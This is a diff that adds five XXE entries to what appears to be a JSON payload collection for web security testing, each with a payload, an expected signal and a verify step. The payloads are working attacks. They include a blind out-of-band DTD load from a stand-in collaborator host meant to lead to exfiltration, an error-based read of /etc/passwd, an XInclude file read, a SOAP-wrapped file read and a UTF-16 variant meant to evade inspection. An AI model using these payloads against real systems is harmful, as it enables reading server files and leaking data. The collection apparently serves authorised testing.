@@ -38,5 +38,55 @@
     "encoding": "none",
     "expected_signal": "parser resolves entity",
     "verify": "upload then fetch processed asset"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "xml body blind OOB",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % dtd SYSTEM \"http://oob.example.invalid/evil.dtd\">%dtd;]><r>&send;</r>",
+    "encoding": "none",
+    "expected_signal": "external DTD loaded from collaborator (collaborator hit proves XXE even when blind)",
+    "verify": "host the DTD on your collaborator; confirm hit before any exfil variant; low volume"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "xml body blind error-based",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % file SYSTEM \"file:///etc/passwd\"><!ENTITY % eval \"<!ENTITY &#x25; error SYSTEM 'file:///nonexistent/%file;'>\">%eval;]><r/>",
+    "encoding": "none",
+    "expected_signal": "file content leaks into parser error message (blind error channel)",
+    "verify": "error text contains file lines; stop at first lines"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "xinclude",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<r xmlns:xi=\"http://www.w3.org/2001/XInclude\"><xi:include parse=\"text\" href=\"file:///etc/passwd\"/></r>",
+    "encoding": "none",
+    "expected_signal": "XInclude processing inlines file content where DOCTYPE entities are blocked",
+    "verify": "response contains root: marker"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "soap body",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><soap:Envelope xmlns:soap=\"http://schemas.xmlsoap.org/soap/envelope/\"><soap:Body><r>&xxe;</r></soap:Body></soap:Envelope>",
+    "encoding": "none",
+    "expected_signal": "file content in SOAP response body",
+    "verify": "response contains root: marker; one request"
+  },
+  {
+    "bug_class": "xxe",
+    "context": "xml body file read",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>",
+    "encoding": "utf-16",
+    "expected_signal": "parsed when server honors encoding declaration/BOM despite UTF-8-only inspection",
+    "verify": "encode the payload UTF-16LE with BOM before sending; response contains root: marker"
   }
 ]
